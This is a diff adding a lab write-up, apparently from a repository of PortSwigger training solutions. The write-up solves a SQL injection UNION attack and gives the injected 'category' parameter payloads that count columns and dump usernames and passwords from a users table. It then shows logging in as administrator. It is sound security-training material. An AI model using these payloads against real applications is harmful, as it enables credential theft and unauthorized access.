@@ -302,3 +302,44 @@
 >
 > ![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d92c7e15-3369-4e35-8393-a3a4a1364938)
 
+
+***
+
+
+# LAB - 10
+## SQL injection UNION attack, retrieving multiple values in a single column
+
+- About
+  - The results from the query are returned in the application's response, so we are using a UNION attack to retrieve data from other tables.
+
+  - The database contains a different table called users, with columns called username and password.
+
+  - To solve the lab, perform a SQL injection UNION attack that retrieves all usernames and passwords, and use the information to log in as the administrator user.
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/abf61eab-becd-4096-b362-386cd99aaa57)
+
+**(a)** First we have to check the number of columns :
+
+  - `category=Pets'+union+select+null,null--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/2429433c-90e4-430f-9c52-536719951c22)
+
+**(b)** Then we check for the string related column :
+
+  - `category=Pets'+union+select+null,null,'a'--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/0f4e6356-4c2f-4ab0-97b8-065828127d8f)
+
+**(c)** Then we give username and password as concatenated string
+
+  - `category=Pets+union+select+null,username||'~'||password+from+users--`
+  - User credentials with `~` separator
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/0bd2b492-0173-4385-a45c-fb4d55f3d549)
+
+**(d)** Logging in with the provided credentials
+
+  - **logged in**
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/8ca1f135-208f-4bb7-a73b-c4d6aa2f20f9)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/b1174e7c-eb18-4a41-a18e-da65794037e4)
